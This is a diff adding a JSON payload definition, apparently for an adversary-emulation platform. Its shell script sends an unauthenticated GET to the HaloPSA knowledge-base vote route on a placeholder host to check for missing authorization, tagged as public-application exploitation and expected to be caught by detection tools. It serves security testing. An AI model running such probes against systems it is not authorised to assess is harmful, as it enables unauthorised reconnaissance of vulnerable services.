@@ -1,0 +1,35 @@
+{
+  "command_content": "URL=\"https://host.example.com/api/kbarticle/vote\"\nBODY=$(mktemp /tmp/halopsa-kbvote.XXXXXX) || { echo \"[*] could not create a temporary file, no request was sent\"; exit 0; }\necho \"[*] GET $URL with no authentication header\"\nCODE=$(curl -s -S -m 15 -X GET -o \"$BODY\" -w '%{http_code}' -H 'Accept: application/json' -A 'adversary-emulation-probe/1.0' \"$URL\" 2>\"$BODY.err\")\nRC=$?\nif [ \"$RC\" -ne 0 ]; then\n  echo \"[*] the request did not complete, curl exit code $RC\"\n  head -c 200 \"$BODY.err\" 2>/dev/null | tr -d '\\r'\n  echo \"\"\nelse\n  echo \"[+] HTTP status: $CODE\"\n  echo \"[+] first 500 characters of the response body:\"\n  head -c 500 \"$BODY\" 2>/dev/null | tr -d '\\r'\n  echo \"\"\nfi\nrm -f \"$BODY\" \"$BODY.err\"\necho \"[*] residual artifacts: $(ls /tmp/halopsa-kbvote.* 2>/dev/null | wc -l)\"\nexit 0",
+  "command_executor": "sh",
+  "payload_attack_patterns": [
+    "T1190"
+  ],
+  "payload_cleanup_command": "rm -f /tmp/halopsa-kbvote.* 2>/dev/null\necho \"[*] residual artifacts: $(ls /tmp/halopsa-kbvote.* 2>/dev/null | wc -l)\"\nexit 0",
+  "payload_cleanup_executor": "sh",
+  "payload_description": "Sends one GET request to the HaloPSA /api/kbarticle/vote path with no authentication header, no body and no vote parameter, then prints the HTTP status code and the first 500 characters of the response. On an affected build the route is reachable without authorization and answers an anonymous caller instead of rejecting the call. The host is written as host.example.com and must be pointed at the system under assessment before execution.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "b2710bec-b61e-5325-87b2-4f82ecb41527",
+  "payload_name": "HaloPSA knowledge base vote route request (Linux)",
+  "payload_platforms": [
+    "Linux"
+  ],
+  "payload_type": "Command"
+}
